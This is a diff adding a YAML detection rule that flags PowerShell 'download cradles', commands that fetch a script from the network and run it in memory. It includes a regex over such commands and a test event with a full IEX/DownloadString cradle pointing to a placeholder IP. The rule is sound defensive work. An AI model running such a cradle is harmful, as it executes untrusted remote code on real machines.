@@ -1,0 +1,49 @@
+id: windows-powershell-download-cradle
+name: PowerShell download cradle
+description: >-
+  PowerShell downloads content from the network and executes it in memory
+  (Net.WebClient DownloadString, Invoke-WebRequest / iwr piped to
+  Invoke-Expression / iex, and similar). This "download cradle" pattern is
+  the most common way to start fileless malware.
+severity: high
+category: execution
+os: windows
+mitre: [T1059.001, T1105]
+tags: [powershell, download]
+confidence: 0.75
+title: "PowerShell download cradle on {{host}}"
+summary: "{{process.user}}: {{process.cmdline}} {{fields.script_text}}"
+potential_impact: >-
+  Remote code is fetched and executed without touching disk, bypassing
+  file-based antivirus.
+recommended_response: >-
+  Identify the URL that was contacted, block it, and retrieve the payload for
+  analysis. Review the parent process (Office, browser, script host) to find
+  the entry vector and isolate the host if the payload is malicious.
+false_positives:
+  - Installers and bootstrap scripts of legitimate tools (e.g. package managers such as Chocolatey) that use iex on downloaded installers.
+detect:
+  match:
+    any:
+      - category: process
+        action: script_execution
+        tags: download_cradle
+        any:
+          - tags: invoke_expression
+          - tags: encoded_command
+          - tags: amsi_bypass
+      - category: process
+        action: process_start
+        process.name|basename: [powershell.exe, pwsh.exe, powershell_ise.exe]
+        process.cmdline|regex: '(downloadstring|downloaddata|net\.webclient|invoke-webrequest|invoke-restmethod|\biwr\s|\birm\s|start-bitstransfer|msxml2\.xmlhttp).*(\biex\b|invoke-expression|\|\s*iex)|(\biex\b|invoke-expression).*(downloadstring|downloaddata|net\.webclient|invoke-webrequest|invoke-restmethod|\biwr\s|\birm\s)'
+tests:
+  - name: classic cradle
+    expect: 2
+    events:
+      - {category: process, action: process_start, process: {name: powershell.exe, cmdline: "powershell -nop -c \"IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.5/a.ps1')\""}}
+      - {category: process, action: script_execution, tags: [powershell, download_cradle, invoke_expression]}
+  - name: download without execution
+    expect: 0
+    events:
+      - {category: process, action: process_start, process: {name: powershell.exe, cmdline: "powershell Invoke-WebRequest https://example.org/file.zip -OutFile C:\\tmp\\file.zip"}}
+      - {category: process, action: script_execution, tags: [powershell, download_cradle]}
